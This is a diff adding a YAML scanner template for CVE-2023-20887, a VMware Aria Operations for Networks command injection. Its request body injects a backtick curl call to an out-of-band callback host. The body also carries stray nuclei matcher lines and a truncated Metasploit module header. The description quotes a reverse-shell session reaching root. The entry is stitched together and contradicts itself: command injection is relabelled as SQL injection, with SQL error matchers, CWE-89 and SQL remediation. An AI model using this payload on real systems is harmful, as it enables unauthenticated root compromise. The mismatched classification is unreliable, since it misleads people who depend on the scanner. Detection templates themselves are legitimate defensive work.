@@ -1,0 +1,159 @@
+Id:
+VulnIde: 'vuln-Tss-5661'
+Name: 'VMware Aria Operations for Networks 命令注入漏洞（CVE-2023-20887）'
+CVEId: 'CVE-2023-20887'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/saas./resttosaasservlet'
+    Headers: |-
+      Content-Type: application/x-thrift
+    PostData: |-
+      [1,"createSupportBundle",1,0,{"1":{"str":"1111"},"2":{"str":"`curl {{interactsh-url}}`"},"3":{"str":"value3"},"4":{"lst":["str",2,"AAAA","BBBB"]}}]
+      stop-at-first-match: true
+      matchers-condition: and
+      matchers:
+      - type: word
+      part: interactsh_protocol
+      words:
+      - "http"
+      - type: word
+      part: body
+      words:
+      - 'createSupportBundle'
+      - type: status
+      status:
+      - 200
+      ##
+      # This module requires Metasploit: https://metasploit.com/download
+      # Current source: https://github.com/rapid7/metasploit-framework
+      ##
+      class MetasploitModule < Msf::Exploit::Remote
+      Rank = ExcellentRanking
+      include Msf::Exploit::Remote::HttpClient
+      include Msf::Exploit::CmdStager
+      prepend Msf::Exploit::Remote::AutoCheck
+      def initialize(info = {})
+      super(
+      update_info(
+      info,
+      'Name' => 'VMWare Aria Operations for Networks (vRealize Network Insight) pre-authenticated RCE',
+      'Description' => %q{
+      VMWare Aria Operations for Networks (vRealize Network Insight) is vulnerable to command injection when accepting user input through the Apache Thrift RPC interface. This vulnerability allows a remote unauthenticated attacker to execute arbitrary commands on the underlying operating system as the root user. The RPC interface is protected by a reverse proxy which can be bypassed. VMware has evaluated the severity of this issue to be in the Critical severity range with a maximum CVSSv3 base score of 9.8.
+      a malicious actor can get remote code execution in the context of 'root' on the appliance.
+      VMWare 6.x version are vulnerable.
+      This module exploits the vulnerability to upload and execute payloads gaining root privileges.
+      },
+      'License' => MSF_LICENSE,
+      'Author' => [
+      'Sina Kheirkhah', # Metasploit Module (@SinSinology) of Summoning Team (@SummoningTeam) on twitter
+      ],
+      'References' => [
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】VMware Aria Operations for Networks 命令注入漏洞（CVE-2023-20887）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-20887%3Cbr%3E
+  PSE-2023-20887 VMWare Aria Operations for Networks（Veritas Network Insight）未经身份验证的RCE%3C/p%3E
+  %3Cp%3E##技术分析%3Cbr%3E
+  该漏洞的根本原因分析可以在我的博客上找到：%3Cbr%3E
+  %3Ca href="https://summoning.team/blog/vmware-vrealize-network-insight-rce-cve-2023-20887/"%3Ehttps://summoning.team/blog/vmware-vrealize-network-insight-rce-cve-2023-20887/%3C/a%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719420133161356.gif" alt="image"%3E%3C/p%3E
+  %3Cp%3E##总结%3Cbr%3E
+  当通过Apache Thrift PPC接口接受用户输入时，VMWare Aria Operations for Networks（Veritas Network Insight）容易受到命令注入的攻击。此漏洞允许未经身份验证的远程攻击者以根用户身份在底层操作系统上执行任意命令。PRC接口由可以绕过的反向代理保护。VMware已评估此问题的严重性为“严重”严重性范围，CVSSv3最高基本分为9.8。%3Cbr%3E
+  恶意行为者可以在设备上的“根”上下文中获得远程代码执行。%3Cbr%3E
+  VMWare 6.x版本容易受到攻击。%3C/p%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython CVE-2023-20887.py --url https://192.168.116.100 --attacker 192.168.116.1:1337
+  VMWare Aria Operations for Networks (vRealize Network Insight) pre-authenticated RCE || Sina Kheirkhah (@SinSinology) of Summoning Team (@SummoningTeam)
+  (*) Starting handler
+  (+) Received connection from 192.168.116.100
+  (+) pop thy shell! (it's ready)
+  sudo bash
+  id
+  uid=0(root) gid=0(roo
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9870）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109870
+  https://github.com/sinsinology/CVE-2023-20887
+  https://github.com/rapid7/metasploit-framework
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: VMware Aria Operations for Networks 命令注入漏洞（CVE-2023-20887）
+    Description: |
+      【语料描述】VMware Aria Operations for Networks 命令注入漏洞（CVE-2023-20887）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-20887%3Cbr%3E
+      PSE-2023-20887 VMWare Aria Operations for Networks（Veritas Network Insight）未经身份验证的RCE%3C/p%3E
+      %3Cp%3E##技术分析%3Cbr%3E
+      该漏洞的根本原因分析可以在我的博客上找到：%3Cbr%3E
+      %3Ca href="https://summoning.team/blog/vmware-vrealize-network-insight-rce-cve-2023-20887/"%3Ehttps://summoning.team/blog/vmware-vrealize-network-insight-rce-cve-2023-20887/%3C/a%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719420133161356.gif" alt="image"%3E%3C/p%3E
+      %3Cp%3E##总结%3Cbr%3E
+      当通过Apache Thrift PPC接口接受用户输入时，VMWare Aria Operations for Networks（Veritas Network Insight）容易受到命令注入的攻击。此漏洞允许未经身份验证的远程攻击者以根用户身份在底层操作系统上执行任意命令。PRC接口由可以绕过的反向代理保护。VMware已评估此问题的严重性为“严重”严重性范围，CVSSv3最高基本分为9.8。%3Cbr%3E
+      恶意行为者可以在设备上的“根”上下文中获得远程代码执行。%3Cbr%3E
+      VMWare 6.x版本容易受到攻击。%3C/p%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython CVE-2023-20887.py --url https://192.168.116.100 --attacker 192.168.116.1:1337
+      VMWare Aria Operations for Networks (vRealize Network Insight) pre-authenticated RCE || Sina Kheirkhah (@SinSinology) of Summoning Team (@SummoningTeam)
+      (*) Starting handler
+      (+) Received connection from 192.168.116.100
+      (+) pop thy shell! (it's ready)
+      sudo bash
+      id
+      uid=0(root) gid=0(roo
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9870）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9870)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9870). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
